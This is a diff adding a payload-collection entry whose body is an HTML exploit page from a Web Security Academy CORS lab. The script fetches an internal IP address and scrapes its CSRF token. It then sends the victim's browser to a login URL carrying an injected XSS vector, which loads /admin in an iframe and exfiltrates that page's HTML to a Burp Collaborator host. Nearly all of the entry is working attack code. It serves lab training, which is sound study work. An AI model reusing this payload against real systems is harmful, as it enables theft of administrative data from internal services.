@@ -1,0 +1,42 @@
+id: wsa/cors/lab-04/cors-lab-04-step-3.html
+title: cors-lab-04-step-3.html
+category: Payloads
+tool: null
+vuln_class: Cors
+tags:
+- wsa
+- cors
+- html
+source_repo: Web-Security-Academy-Series
+source_path: cors/lab-04/cors-lab-04-step-3.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/cors/lab-04/cors-lab-04-step-3.html
+source_license: GPL-3.0-or-later
+upstream_hash: 81fbed3fd8617ee1004c5a3c45aef81840a4ce62e1064a61d4f6701225cdac50
+ingest_hash: 1a6cc5559892f3d262edc017401c10c38fe6515aa652cf70e005a57890053dee
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # cors-lab-04-step-3.html
+
+  ```html
+  <html>
+      <script>
+          collaboratorURL = 'http://d4i329wl1e1wjgh7cec94oo51w7mvb.burpcollaborator.net'
+          url = 'http://192.168.0.181:8080'
+
+          fetch(url)
+          .then(response => response.text())
+          .then(text =>{
+              try {
+                  xss_vector = '"><iframe src=/admin onload="new Image().src=\''+collaboratorURL+'?code=\'+encodeURIComponent(this.contentWindow.document.body.innerHTML)">';
+                  login_path = '/login?username='+encodeURIComponent(xss_vector)+'&password=random&csrf='+text.match(/csrf" value="([^"]+)"/);
+                  location = url + login_path;
+
+              } catch(err){
+
+              }
+          });
+      </script>
+  </html>
+  ```
